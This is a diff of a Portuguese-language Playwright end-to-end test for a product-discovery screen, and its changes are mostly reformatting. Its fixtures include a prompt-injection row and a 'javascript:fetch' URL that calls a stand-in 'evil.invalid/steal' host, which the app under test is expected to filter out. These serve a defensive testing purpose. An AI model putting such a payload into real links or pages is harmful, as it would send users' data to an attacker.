@@ -112,7 +112,12 @@ const ROWS: FakeWinningHunterRow[] = [
   row('e2e-mask', `Bluetooth Sleep Mask. ${INJECTION}`, MASK, 50),
   row('e2e-brush', 'Reusable Lint Brush', BRUSH, 40),
   row('e2e-injected', 'Organizer from a page that talks to AI', INJECTED_PAGE, 30),
-  row('e2e-js', 'Linha com endereço perigoso', 'javascript:fetch("https://evil.invalid/steal")', 20),
+  row(
+    'e2e-js',
+    'Linha com endereço perigoso',
+    'javascript:fetch("https://evil.invalid/steal")',
+    20,
+  ),
 ];
 /** Os endereços DISTINTOS que o lote deve guardar (o repetido e o `javascript:` ficam de fora). */
 const EXPECTED_FOUND = 5;
@@ -303,9 +308,10 @@ test('a tela Descoberta mostra o lote ordenado, com motivo, evidência e limita�
   const bytes = await firstLoadScriptBytes(context, '/descoberta', async (p) => {
     await expect(p.getByTestId('batch-summary')).toBeVisible();
   });
-  expect(bytes, `JS da primeira carga de /descoberta: ${Math.round(bytes / 1024)} KB`).toBeLessThanOrEqual(
-    FIRST_LOAD_BUDGET_BYTES,
-  );
+  expect(
+    bytes,
+    `JS da primeira carga de /descoberta: ${Math.round(bytes / 1024)} KB`,
+  ).toBeLessThanOrEqual(FIRST_LOAD_BUDGET_BYTES);
 });
 
 let withCost: { candidateId: string; productId: string };
@@ -319,7 +325,9 @@ test('a porta 1: o dono escolhe dois candidatos na tela; cada um vira um produto
 
   // O produto que a conformidade recusou não se escolhe: não tem caixa.
   const spy = await candidateByTitle(firstBatch.id, 'Spy Camera');
-  await expect(page.getByTestId(`candidate-${spy.id}`).getByTestId('candidate-select')).toHaveCount(0);
+  await expect(page.getByTestId(`candidate-${spy.id}`).getByTestId('candidate-select')).toHaveCount(
+    0,
+  );
 
   const rackRow = page.getByTestId(`candidate-${rack.id}`);
   await rackRow.getByTestId('candidate-select').check();
@@ -330,9 +338,17 @@ test('a porta 1: o dono escolhe dois candidatos na tela; cada um vira um produto
 
   const after = (await discoveryCandidatesOf(firstBatch.id)).filter((c) => c.productId !== null);
   expect(after.map((c) => c.id).sort()).toEqual([rack.id, mask.id].sort());
-  withCost = { candidateId: rack.id, productId: after.find((c) => c.id === rack.id)?.productId as string };
-  withoutCost = { candidateId: mask.id, productId: after.find((c) => c.id === mask.id)?.productId as string };
-  await expect(page.getByTestId(`candidate-${rack.id}`).getByTestId('candidate-in-progress')).toBeVisible();
+  withCost = {
+    candidateId: rack.id,
+    productId: after.find((c) => c.id === rack.id)?.productId as string,
+  };
+  withoutCost = {
+    candidateId: mask.id,
+    productId: after.find((c) => c.id === mask.id)?.productId as string,
+  };
+  await expect(
+    page.getByTestId(`candidate-${rack.id}`).getByTestId('candidate-in-progress'),
+  ).toBeVisible();
 
   // No Ledger: dois `product.submitted` em modo descoberta (com o custo que o dono deu, ou sem) e as duas escolhas.
   const events = await ledgerSince(head);
@@ -345,10 +361,9 @@ test('a porta 1: o dono escolhe dois candidatos na tela; cada um vira um produto
       discovery: { source: 'winninghunter' },
     });
   }
-  expect(submitted.map((e) => (e.payload as { unitCostCents: number | null }).unitCostCents).sort()).toEqual([
-    610,
-    null,
-  ]);
+  expect(
+    submitted.map((e) => (e.payload as { unitCostCents: number | null }).unitCostCents).sort(),
+  ).toEqual([610, null]);
   expect(events.filter((e) => e.type === 'discovery.candidate.selected')).toHaveLength(2);
 
   // Escolher de novo o mesmo candidato é recusado (409) e não abre um segundo fluxo.
